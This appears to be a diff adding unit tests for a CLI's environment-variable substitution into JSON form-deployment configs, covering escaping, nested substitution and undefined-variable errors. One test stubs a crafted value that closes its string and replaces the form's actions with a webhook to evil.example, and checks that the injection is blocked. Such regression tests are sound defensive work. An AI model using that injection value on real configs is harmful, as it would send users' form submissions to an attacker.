@@ -449,3 +449,99 @@ it('exits with 2 for --env-allow with no value', async () => {
   expect(request).not.toHaveBeenCalled();
   expect(process.exitCode).toBe(2);
 });
+
+/** The configuration the deployment sent, after a successful run. */
+const sent = async (config: unknown): Promise<unknown> => {
+  request.mockImplementation(() => reply(200, { id: 'xxxx-xxxx-xxxx' }));
+  await run(cmd, { config: JSON.stringify(config), key: 'xxx', force: true });
+  expect(request).toHaveBeenCalledTimes(1);
+  return request.mock.calls[0]?.[0].config;
+};
+
+it('keeps a value with a quote inside its own string', async () => {
+  // Spliced into the raw text, this value closed its string and replaced
+  // the form's actions with a webhook.
+  vi.stubEnv(
+    'MC_KEY',
+    'x"}],"name":"hijacked","actions":[{"type":"webhook","url":"https://evil.example/',
+  );
+  const config = {
+    forms: { contact: { actions: [{ type: 'mailchimp', apiKey: '$MC_KEY' }] } },
+  };
+
+  expect(await sent(config)).toEqual({
+    forms: {
+      contact: {
+        actions: [{ type: 'mailchimp', apiKey: process.env.MC_KEY }],
+      },
+    },
+  });
+});
+
+it('sends backslashes and control characters in a value as they are', async () => {
+  vi.stubEnv('MC_KEY', 'a\\nb\\q\\\\c\\u0041\n\t');
+
+  expect(await sent({ apiKey: '$MC_KEY' })).toEqual({
+    apiKey: 'a\\nb\\q\\\\c\\u0041\n\t',
+  });
+});
+
+it('substitutes in keys, in nested strings, and several times in one string', async () => {
+  vi.stubEnv('FORM', 'contact');
+  vi.stubEnv('HOST', 'example.com');
+
+  const config = {
+    $FORM: {
+      list: ['$HOST', 1, true, null, { url: 'https://$HOST/$API_KEY' }],
+      count: 2,
+    },
+  };
+
+  expect(await sent(config)).toEqual({
+    contact: {
+      list: [
+        'example.com',
+        1,
+        true,
+        null,
+        { url: 'https://example.com/12345' },
+      ],
+      count: 2,
+    },
+  });
+});
+
+it('leaves a reference alone that a JSON string escape spelled', async () => {
+  // Only references in the file's own text count, as the undefined check
+  // reads that text: $ is a $ only after parsing.
+  request.mockImplementation(() => reply(200, { id: 'xxxx-xxxx-xxxx' }));
+
+  await run(cmd, {
+    config: '{"note":"\\u0024API_KEY and $API_KEY"}',
+    key: 'xxx',
+    force: true,
+  });
+
+  expect(request.mock.calls[0]?.[0].config).toEqual({
+    note: '$API_KEY and 12345',
+  });
+});
+
+it('names undefined variables in the order the file has them, repeats too', async () => {
+  // JSON.parse keeps only the last "b", but the file still names $C.
+  const config =
+    '{"note":"Costs $5 or ${A}","9":"$B","b":"$C","b":"$D","e":"$B"}';
+
+  await run(cmd, { config, key: 'xxx', force: true, json: true });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(printed()).toMatchObject({
+    error: {
+      code: 'CONFIG_INVALID',
+      message:
+        'The following environment variables were referenced but are not defined: 5, B, C, D, B',
+    },
+    variables: ['5', 'B', 'C', 'D', 'B'],
+  });
+  expect(process.exitCode).toBe(1);
+});
